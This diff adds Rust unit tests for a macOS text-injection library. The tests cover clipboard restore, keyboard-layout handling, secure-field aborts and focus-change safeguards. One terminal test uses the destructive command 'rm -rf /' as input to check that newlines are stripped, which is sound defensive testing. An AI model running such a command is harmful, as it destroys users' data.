+                    SensitiveBytes::new(b"user-copied-newer-data".to_vec()),
+                )],
+            }];
+        }
+        Ok(written)
+    }
+
+    fn restore_snapshot(
+        &mut self,
+        snapshot: &PasteboardSnapshot,
+        markers: TransientMarkers,
+    ) -> MacOsResult<()> {
+        self.restore_count += 1;
+        self.last_restored_markers = Some(markers);
+        self.change_count += 1;
+        self.items = snapshot
+            .items
+            .iter()
+            .map(|item| PasteboardItemSnapshot {
+                representations: item
+                    .representations
+                    .iter()
+                    .map(|(uti, bytes)| (uti.clone(), SensitiveBytes::new(bytes.expose().to_vec())))
+                    .collect(),
+            })
+            .collect();
+        Ok(())
+    }
+}
+
+#[derive(Debug, Default)]
+struct MockKeyEvents {
+    v_keycode: u16,
+    posted_cmd_v_keycodes: Vec<u16>,
+    posted_unicode_chunks: Vec<Vec<u16>>,
+}
+
+impl KeyEventBackend for MockKeyEvents {
+    fn resolve_v_keycode(&self) -> MacOsResult<u16> {
+        Ok(self.v_keycode)
+    }
+
+    fn post_cmd_v(&mut self, v_keycode: u16, _settle_delay: Duration) -> MacOsResult<()> {
+        self.posted_cmd_v_keycodes.push(v_keycode);
+        Ok(())
+    }
+
+    fn post_unicode_chunks(
+        &mut self,
+        chunks: &[Vec<u16>],
+        _pace_delay: Duration,
+    ) -> MacOsResult<()> {
+        self.posted_unicode_chunks.extend(chunks.iter().cloned());
+        Ok(())
+    }
+}
+
+struct MockDirectAx {
+    outcome: DirectAxOutcome,
+    calls: Vec<(String, String)>,
+}
+
+impl DirectAxBackend for MockDirectAx {
+    fn try_direct_ax_insert(
+        &mut self,
+        bundle_id: &str,
+        text: &str,
+    ) -> MacOsResult<DirectAxOutcome> {
+        self.calls.push((bundle_id.to_owned(), text.to_owned()));
+        Ok(self.outcome)
+    }
+}
+
+struct MockFocusProbe {
+    live: LiveFocusState,
+}
+
+impl FocusProbeBackend for MockFocusProbe {
+    fn probe_security_and_focus(&self) -> MacOsResult<LiveFocusState> {
+        Ok(self.live.clone())
+    }
+}
+
+#[derive(Default)]
+struct RecordingSleeper {
+    durations: Vec<Duration>,
+}
+
+impl Sleeper for RecordingSleeper {
+    fn sleep(&mut self, duration: Duration) {
+        self.durations.push(duration);
+    }
+}
+
+#[test]
+fn injection_multi_uti_snapshot_transient_write_and_200ms_guarded_restore() -> MacOsResult<()> {
+    let focus = FocusSnapshot {
+        bundle_id: "com.microsoft.VSCode".to_owned(),
+        pid: 123,
+        focused_element_hash: Some(0x99),
+        window_title_hash: None,
+    };
+    let mut injector = TextInjector::new(
+        MockPasteboard::with_rich_items(),
+        MockKeyEvents {
+            v_keycode: KVK_ANSI_PERIOD, // Dvorak 'v'
+            ..MockKeyEvents::default()
+        },
+        MockDirectAx {
+            outcome: DirectAxOutcome::FallbackRequired,
+            calls: Vec::new(),
+        },
+        MockFocusProbe {
+            live: LiveFocusState {
+                security: SecuritySignals {
+                    secure_event_input_enabled: false,
+                    focused_subrole: None,
+                    bundle_id: focus.bundle_id.clone(),
+                },
+                focus: focus.clone(),
+            },
+        },
+        RecordingSleeper::default(),
+        InjectionConfig::default(),
+    )?;
+
+    let res = injector.inject("hello world", &focus)?;
+    assert_eq!(res, InjectionResult::PastedAndRestored);
+
+    // VS Code is not in conservative native AppKit Direct-AX allowlist.
+    assert!(!is_direct_ax_allowlisted_bundle("com.microsoft.VSCode"));
+    assert!(injector.direct_ax().calls.is_empty());
+
+    // Dvorak keycode was posted and 200 ms restore delay was requested.
+    assert_eq!(
+        injector.key_events().posted_cmd_v_keycodes,
+        vec![KVK_ANSI_PERIOD]
+    );
+    assert!(
+        injector
+            .sleeper()
+            .durations
+            .contains(&Duration::from_millis(DEFAULT_RESTORE_DELAY_MS))
+    );
+
+    // Transient + AutoGenerated markers were attached on both write and restore.
+    let written = injector.pasteboard().last_written_markers;
+    assert_eq!(
+        written,
+        Some(TransientMarkers {
+            transient: true,
+            auto_generated: true,
+            concealed: false,
+        })
+    );
+    assert_eq!(injector.pasteboard().restore_count, 1);
+    // Rich multi-UTI HTML + plain-text representations survived intact.
+    assert_eq!(injector.pasteboard().items.len(), 1);
+    let restored_reps = &injector.pasteboard().items[0].representations;
+    assert_eq!(restored_reps[0].0, "public.html");
+    assert_eq!(restored_reps[0].1.expose(), b"<b>hello</b>");
+    assert_eq!(restored_reps[1].0, NSPB_TYPE_STRING);
+    assert_eq!(restored_reps[1].1.expose(), b"hello");
+    Ok(())
+}
+
+#[test]
+fn injection_aborts_restore_when_change_count_diverges() -> MacOsResult<()> {
+    let focus = FocusSnapshot {
+        bundle_id: "com.google.Chrome".to_owned(),
+        pid: 456,
+        focused_element_hash: Some(0xAA),
+        window_title_hash: None,
+    };
+    let mut pb = MockPasteboard::with_rich_items();
+    pb.external_bump_after_write = true;
+
+    let mut injector = TextInjector::new(
+        pb,
+        MockKeyEvents {
+            v_keycode: KVK_ANSI_V,
+            ..MockKeyEvents::default()
+        },
+        MockDirectAx {
+            outcome: DirectAxOutcome::FallbackRequired,
+            calls: Vec::new(),
+        },
+        MockFocusProbe {
+            live: LiveFocusState {
+                security: SecuritySignals {
+                    secure_event_input_enabled: false,
+                    focused_subrole: None,
+                    bundle_id: focus.bundle_id.clone(),
+                },
+                focus: focus.clone(),
+            },
+        },
+        RecordingSleeper::default(),
+        InjectionConfig::default(),
+    )?;
+
+    let res = injector.inject("dictated text", &focus)?;
+    assert_eq!(
+        res,
+        InjectionResult::PastedWithoutRestore {
+            reason: RestoreSkipReason::ChangeCountDiverged
+        }
+    );
+    assert_eq!(injector.pasteboard().restore_count, 0);
+    // Newer user clipboard data was NOT clobbered.
+    assert_eq!(
+        injector.pasteboard().items[0].representations[0].1.expose(),
+        b"user-copied-newer-data"
+    );
+    Ok(())
+}
+
+#[test]
+fn injection_honors_restore_clipboard_false_without_reading_prior_pasteboard() -> MacOsResult<()> {
+    let focus = FocusSnapshot {
+        bundle_id: "com.google.Chrome".to_owned(),
+        pid: 789,
+        focused_element_hash: None,
+        window_title_hash: None,
+    };
+    let mut injector = TextInjector::new(
+        MockPasteboard::with_rich_items(),
+        MockKeyEvents {
+            v_keycode: KVK_ANSI_V,
+            ..MockKeyEvents::default()
+        },
+        MockDirectAx {
+            outcome: DirectAxOutcome::FallbackRequired,
+            calls: Vec::new(),
+        },
+        MockFocusProbe {
+            live: LiveFocusState {
+                security: SecuritySignals {
+                    secure_event_input_enabled: false,
+                    focused_subrole: None,
+                    bundle_id: focus.bundle_id.clone(),
+                },
+                focus: focus.clone(),
+            },
+        },
+        RecordingSleeper::default(),
+        InjectionConfig {
+            restore_clipboard: false,
+            ..InjectionConfig::default()
+        },
+    )?;
+
+    let res = injector.inject("write only", &focus)?;
+    assert_eq!(
+        res,
+        InjectionResult::PastedWithoutRestore {
+            reason: RestoreSkipReason::DisabledByConfig
+        }
+    );
+    assert_eq!(injector.pasteboard().read_count, 0);
+    assert_eq!(injector.pasteboard().restore_count, 0);
+    Ok(())
+}
+
+#[test]
+fn injection_uses_verified_direct_ax_fast_path_for_native_appkit_with_zero_clipboard_touch()
+-> MacOsResult<()> {
+    let focus = FocusSnapshot {
+        bundle_id: "com.apple.Notes".to_owned(),
+        pid: 321,
+        focused_element_hash: Some(0x123),
+        window_title_hash: None,
+    };
+    assert!(is_direct_ax_allowlisted_bundle("com.apple.Notes"));
+
+    let mut injector = TextInjector::new(
+        MockPasteboard::with_rich_items(),
+        MockKeyEvents {
+            v_keycode: KVK_ANSI_V,
+            ..MockKeyEvents::default()
+        },
+        MockDirectAx {
+            outcome: DirectAxOutcome::Verified,
+            calls: Vec::new(),
+        },
+        MockFocusProbe {
+            live: LiveFocusState {
+                security: SecuritySignals {
+                    secure_event_input_enabled: false,
+                    focused_subrole: Some("AXTextArea".to_owned()),
+                    bundle_id: focus.bundle_id.clone(),
+                },
+                focus: focus.clone(),
+            },
+        },
+        RecordingSleeper::default(),
+        InjectionConfig::default(),
+    )?;
+
+    let res = injector.inject("native note text", &focus)?;
+    assert_eq!(res, InjectionResult::InsertedDirectAx);
+    assert_eq!(injector.pasteboard().read_count, 0);
+    assert_eq!(injector.pasteboard().write_count, 0);
+    assert!(injector.key_events().posted_cmd_v_keycodes.is_empty());
+    Ok(())
+}
+
+#[test]
+fn injection_aborts_on_security_gate_and_toctou_focus_switch_and_strips_terminal_newlines()
+-> MacOsResult<()> {
+    let start_focus = FocusSnapshot {
+        bundle_id: "com.apple.Notes".to_owned(),
+        pid: 100,
+        focused_element_hash: Some(0x10),
+        window_title_hash: None,
+    };
+
+    // 1. Focus switched to Terminal while ASR/LLM ran -> refuse auto-injection.
+    let mut toctou_injector = TextInjector::new(
+        MockPasteboard::with_rich_items(),
+        MockKeyEvents {
+            v_keycode: KVK_ANSI_V,
+            ..MockKeyEvents::default()
+        },
+        MockDirectAx {
+            outcome: DirectAxOutcome::Verified,
+            calls: Vec::new(),
+        },
+        MockFocusProbe {
+            live: LiveFocusState {
+                security: SecuritySignals {
+                    secure_event_input_enabled: false,
+                    focused_subrole: None,
+                    bundle_id: "com.apple.Terminal".to_owned(),
+                },
+                focus: FocusSnapshot {
+                    bundle_id: "com.apple.Terminal".to_owned(),
+                    pid: 200,
+                    focused_element_hash: Some(0x20),
+                    window_title_hash: None,
+                },
+            },
+        },
+        RecordingSleeper::default(),
+        InjectionConfig::default(),
+    )?;
+    let toctou_res = toctou_injector.inject("hello", &start_focus)?;
+    assert!(matches!(toctou_res, InjectionResult::FocusChanged(_)));
+    assert_eq!(toctou_injector.pasteboard().write_count, 0);
+
+    // 2. Secure field active at injection time -> hard abort.
+    let mut secure_injector = TextInjector::new(
+        MockPasteboard::with_rich_items(),
+        MockKeyEvents {
+            v_keycode: KVK_ANSI_V,
+            ..MockKeyEvents::default()
+        },
+        MockDirectAx {
+            outcome: DirectAxOutcome::Verified,
+            calls: Vec::new(),
+        },
+        MockFocusProbe {
+            live: LiveFocusState {
+                security: SecuritySignals {
+                    secure_event_input_enabled: false,
+                    focused_subrole: Some("AXSecureTextField".to_owned()),
+                    bundle_id: start_focus.bundle_id.clone(),
+                },
+                focus: start_focus.clone(),
+            },
+        },
+        RecordingSleeper::default(),
+        InjectionConfig::default(),
+    )?;
+    assert_eq!(
+        secure_injector.inject("secret", &start_focus)?,
+        InjectionResult::Aborted(ContextAbort::SecureTextField)
+    );
+    assert_eq!(secure_injector.pasteboard().write_count, 0);
+
+    // 3. Targeting terminal intentionally strips newlines & ANSI before writing pasteboard.
+    let term_focus = FocusSnapshot {
+        bundle_id: "com.mitchellh.ghostty".to_owned(),
+        pid: 300,
+        focused_element_hash: Some(0x30),
+        window_title_hash: None,
+    };
+    let mut term_injector = TextInjector::new(
+        MockPasteboard::with_rich_items(),
+        MockKeyEvents {
+            v_keycode: KVK_ANSI_V,
+            ..MockKeyEvents::default()
+        },
+        MockDirectAx {
+            outcome: DirectAxOutcome::FallbackRequired,
+            calls: Vec::new(),
+        },
+        MockFocusProbe {
+            live: LiveFocusState {
+                security: SecuritySignals {
+                    secure_event_input_enabled: false,
+                    focused_subrole: None,
+                    bundle_id: term_focus.bundle_id.clone(),
+                },
+                focus: term_focus.clone(),
+            },
+        },
+        RecordingSleeper::default(),
+        InjectionConfig {
+            restore_clipboard: false,
+            ..InjectionConfig::default()
+        },
+    )?;
+    let _ = term_injector.inject("ls -la\nrm -rf /\x1b[31m", &term_focus)?;
+    let pasted = std::str::from_utf8(
+        term_injector.pasteboard().items[0].representations[0]
+            .1
+            .expose(),
+    )
+    .unwrap_or("");
+    assert!(!pasted.contains('\n'));
+    assert!(!pasted.contains('\r'));
+    assert!(!pasted.contains('\x1b'));
+    Ok(())
+}
+
+#[test]
+fn non_qwerty_dvorak_keycode_resolution_and_surrogate_pair_safe_utf16_chunking() -> MacOsResult<()>
+{
+    // Simulate Dvorak layout where physical keycode 0x09 (ANSI_V) yields 'k',
+    // and physical keycode 0x2F (ANSI_Period / 47) yields 'v'.
+    let mut dvorak_map: HashMap<u16, char> = HashMap::new();
+    dvorak_map.insert(KVK_ANSI_V, 'k');
+    dvorak_map.insert(KVK_ANSI_PERIOD, 'v');
+
+    let resolved = resolve_char_keycode_with('v', |kc| dvorak_map.get(&kc).copied());
+    assert_eq!(resolved, Some(KVK_ANSI_PERIOD));
+    assert_eq!(KVK_COMMAND_LEFT, 55);
+
+    // Surrogate-pair-safe UTF-16 chunking: 9 ASCII + 1 emoji (2 UTF-16 units) must NOT split
+    // the emoji across the 10-unit boundary!
+    let text = "123456789😀🚀end";
+    let chunks = chunk_utf16_surrogate_safe(text, MAX_UNICODE_CHUNK_UTF16_UNITS)?;
+    assert!(chunks.len() >= 2);
+    for chunk in &chunks {
+        assert!(!chunk.is_empty());
+        assert!(chunk.len() <= MAX_UNICODE_CHUNK_UTF16_UNITS);
+        // Every chunk must decode back to valid UTF-8 with zero unpaired surrogates!
+        assert!(String::from_utf16(chunk).is_ok());
+    }
+    let rejoined: String = chunks
+        .iter()
+        .filter_map(|c| String::from_utf16(c).ok())
+        .collect();
+    assert_eq!(rejoined, text);
+
+    // UnicodeFallback mode uses surrogate-safe chunks without touching clipboard.
+    let focus = FocusSnapshot {
+        bundle_id: "com.apple.Terminal".to_owned(),
+        pid: 888,
+        focused_element_hash: None,
+        window_title_hash: None,
+    };
+    let mut injector = TextInjector::new(
+        MockPasteboard::with_rich_items(),
+        MockKeyEvents {
+            v_keycode: KVK_ANSI_V,
+            ..MockKeyEvents::default()
+        },
+        MockDirectAx {
+            outcome: DirectAxOutcome::FallbackRequired,
+            calls: Vec::new(),
+        },
+        MockFocusProbe {
+            live: LiveFocusState {
+                security: SecuritySignals {
+                    secure_event_input_enabled: false,
+                    focused_subrole: None,
+                    bundle_id: focus.bundle_id.clone(),
+                },
+                focus: focus.clone(),
+            },
+        },
+        RecordingSleeper::default(),
+        InjectionConfig {
+            mode: InjectionMode::UnicodeFallback,
+            ..InjectionConfig::default()
+        },
+    )?;
+    let res = injector.inject("123456789😀🚀end", &focus)?;
+    assert_eq!(
+        res,
+        InjectionResult::TypedUnicodeChunks {
+            chunk_count: chunks.len()
+        }
+    );
+    assert_eq!(injector.pasteboard().write_count, 0);
+    assert_eq!(injector.key_events().posted_unicode_chunks, chunks);
+    Ok(())
+}
+
+// ============================================================================
+// 5. Critical-path isolation test (PROG-099)
+// ============================================================================
+
+#[test]
+fn security_critical_path_module_remains_pure_and_isolated() -> Result<(), std::io::Error> {
+    let path = Path::new(env!("CARGO_MANIFEST_DIR")).join("src/security.rs");
+    let source = std::fs::read_to_string(path)?;
+    for forbidden in [
+        "objc2",
+        "libc",
+        "std::fs",
+        "std::net",
+        "std::process",
+        "std::time::SystemTime",
+        "std::time::Instant",
+        "std::thread",
+        "unsafe ",
+    ] {
+        assert!(
+            !source.contains(forbidden),
+            "critical-path module src/security.rs must not depend on `{forbidden}` (PROG-099)"
+        );
+    }
+    Ok(())
+}
+
+#[test]
+fn context_extractor_falls_back_to_value_utf16_slice_aborts_secure_field_and_extracts_terminal_cwd()
+-> Result<(), ContextExtractError> {
+    // 1. AXSecureTextField subrole triggers hard abort.
+    let secure_field_backend = MockContextBackend {
+        secure_input: false,
+        frontmost: FrontmostApp {
+            bundle_id: "com.apple.Safari".to_owned(),
+            app_name: "Safari".to_owned(),
+            pid: 333,
+        },
+        ax_result: Ok(RawAxSnapshot {
+            subrole: Some("AXSecureTextField".to_owned()),
+            selected_text: Some(SensitiveText::new("hunter2".to_owned())),
+            ..RawAxSnapshot::default()
+        }),
+        terminal_cwd: None,
+        last_wake_electron: None,
+        last_timeout_secs: None,
+        query_calls: 0,
+    };
+    let mut secure_ext =
+        ContextExtractor::new(secure_field_backend, ContextExtractorConfig::default())?;
+    assert_eq!(
+        secure_ext.extract_at(10).err(),
+        Some(ContextExtractError::Aborted(ContextAbort::SecureTextField))
+    );
+
+    // 2. When parameterized range is unsupported, falls back to kAXValueAttribute UTF-16 slice.
+    let fallback_backend = MockContextBackend {
+        secure_input: false,
+        frontmost: FrontmostApp {
+            bundle_id: "com.apple.Notes".to_owned(),
+            app_name: "Notes".to_owned(),
+            pid: 444,
+        },
+        ax_result: Ok(RawAxSnapshot {
+            parameterized_surrounding: None,
+            full_value_fallback: Some(SensitiveText::new(
+                "prefix 😀 middle target suffix".to_owned(),
+            )),
+            selected_range: Some((10, 6)),
+            total_chars: Some(30),
+            ..RawAxSnapshot::default()
+        }),
+        terminal_cwd: None,
+        last_wake_electron: None,
+        last_timeout_secs: None,
+        query_calls: 0,
+    };
+    let mut fallback_ext =
+        ContextExtractor::new(fallback_backend, ContextExtractorConfig::default())?;
+    let ctx = fallback_ext.extract_at(20)?;
+    assert!(
+        ctx.app_context
+            .surrounding_context
+            .as_deref()
+            .is_some_and(|s| s.contains("middle"))
+    );
+
+    // 3. Terminal collects shell CWD repo context while refusing AX text scraping.
+    let manifest_dir = PathBuf::from(env!("CARGO_MANIFEST_DIR"));
+    let term_backend = MockContextBackend {
+        secure_input: false,
+        frontmost: FrontmostApp {
+            bundle_id: "com.mitchellh.ghostty".to_owned(),
+            app_name: "Ghostty".to_owned(),
+            pid: 555,
+        },
+        ax_result: Ok(RawAxSnapshot {
+            selected_text: Some(SensitiveText::new("should-never-scrape".to_owned())),
+            parameterized_surrounding: Some(SensitiveText::new("secret-shell-output".to_owned())),
+            ..RawAxSnapshot::default()
+        }),
+        terminal_cwd: Some(manifest_dir),
+        last_wake_electron: None,
+        last_timeout_secs: None,
+        query_calls: 0,
+    };
+    let mut term_ext = ContextExtractor::new(term_backend, ContextExtractorConfig::default())?;
+    let term_ctx = term_ext.extract_at(30)?;
+    assert!(term_ctx.app_context.selected_text.is_none());
+    assert!(term_ctx.app_context.surrounding_context.is_none());
+    assert!(term_ctx.repo_context.is_some());
+    Ok(())
+}
+
+#[test]
+fn context_worker_executes_off_caller_thread() -> Result<(), ContextExtractError> {
+    let caller_thread = std::thread::current().id();
+    let seen_thread = std::sync::Arc::new(std::sync::Mutex::new(None));
+    let seen_clone = std::sync::Arc::clone(&seen_thread);
+
+    struct ThreadProbeBackend {
+        seen: std::sync::Arc<std::sync::Mutex<Option<std::thread::ThreadId>>>,
+    }
+
+    impl SystemContextBackend for ThreadProbeBackend {
+        fn is_secure_event_input_enabled(&self) -> bool {
+            false
+        }
+
+        fn frontmost_app(&self) -> MacOsResult<FrontmostApp> {
+            Ok(FrontmostApp {
+                bundle_id: "com.apple.Notes".to_owned(),
+                app_name: "Notes".to_owned(),
+                pid: 42,
+            })
+        }
+
+        fn query_ax_state(
+            &mut self,
+            _pid: i32,
+            _wake_electron: bool,
+            _timeout_secs: f32,
+        ) -> Result<RawAxSnapshot, AxQueryError> {
+            if let Ok(mut guard) = self.seen.lock() {
+                *guard = Some(std::thread::current().id());
+            }
+            Ok(RawAxSnapshot::default())
+        }
+
+        fn terminal_shell_cwd(&self, _terminal_pid: i32) -> MacOsResult<Option<PathBuf>> {
+            Ok(None)
+        }
+    }
+
+    let extractor = ContextExtractor::new(
+        ThreadProbeBackend { seen: seen_clone },
+        ContextExtractorConfig {
+            collect_repo_symbols: false,
+            ..ContextExtractorConfig::default()
+        },
+    )?;
+    let worker = owo_macos::ContextWorker::spawn(extractor)?;
+    let _ctx = worker.extract_at(100)?;
+    let worker_thread = seen_thread.lock().ok().and_then(|g| *g);
+    assert!(worker_thread.is_some());
+    assert_ne!(worker_thread, Some(caller_thread));
+    Ok(())
+}
+
+#[test]
+fn injection_falls_back_when_direct_ax_unverified_and_respects_always_deny_and_concealed()
+-> MacOsResult<()> {
+    let focus = FocusSnapshot {
+        bundle_id: "com.apple.Notes".to_owned(),
+        pid: 321,
+        focused_element_hash: Some(0x123),
+        window_title_hash: None,
+    };
+
+    let mut pb = MockPasteboard::with_rich_items();
+    pb.behavior = PasteboardAccessBehavior::AlwaysDeny;
+
+    let mut injector = TextInjector::new(
+        pb,
+        MockKeyEvents {
+            v_keycode: KVK_ANSI_V,
+            ..MockKeyEvents::default()
+        },
+        MockDirectAx {
+            outcome: DirectAxOutcome::FallbackRequired,
+            calls: Vec::new(),
+        },
+        MockFocusProbe {
+            live: LiveFocusState {
+                security: SecuritySignals {
+                    secure_event_input_enabled: false,
+                    focused_subrole: Some("AXTextArea".to_owned()),
+                    bundle_id: focus.bundle_id.clone(),
+                },
+                focus: focus.clone(),
+            },
+        },
+        RecordingSleeper::default(),
+        InjectionConfig {
+            mark_concealed: true,
+            ..InjectionConfig::default()
+        },
+    )?;
+
+    let res = injector.inject("fallback text", &focus)?;
+    assert_eq!(
+        res,
+        InjectionResult::PastedWithoutRestore {
+            reason: RestoreSkipReason::AccessDenied
+        }
+    );
+    assert_eq!(injector.direct_ax().calls.len(), 1);
+    assert_eq!(injector.pasteboard().read_count, 0);
+    assert_eq!(injector.pasteboard().write_count, 1);
+    assert_eq!(
+        injector.pasteboard().last_written_markers,
+        Some(TransientMarkers {
+            transient: true,
+            auto_generated: true,
+            concealed: true,
+        })
+    );
+    Ok(())
+}
+
+#[test]
+fn config_and_chunk_size_validation_fail_closed() {
+    assert!(
+        HotkeyStateMachine::new(HotkeyConfig {
+            hold_threshold_ns: 0,
+            ..HotkeyConfig::default()
+        })
+        .is_err()
+    );
+    assert!(chunk_utf16_surrogate_safe("abc", 1).is_err());
+    assert!(chunk_utf16_surrogate_safe("abc", 21).is_err());
+    // Read-only HIToolbox AppleFnUsageType probe never panics in headless CI.
+    let _status = owo_macos::read_apple_fn_usage_type();
+}
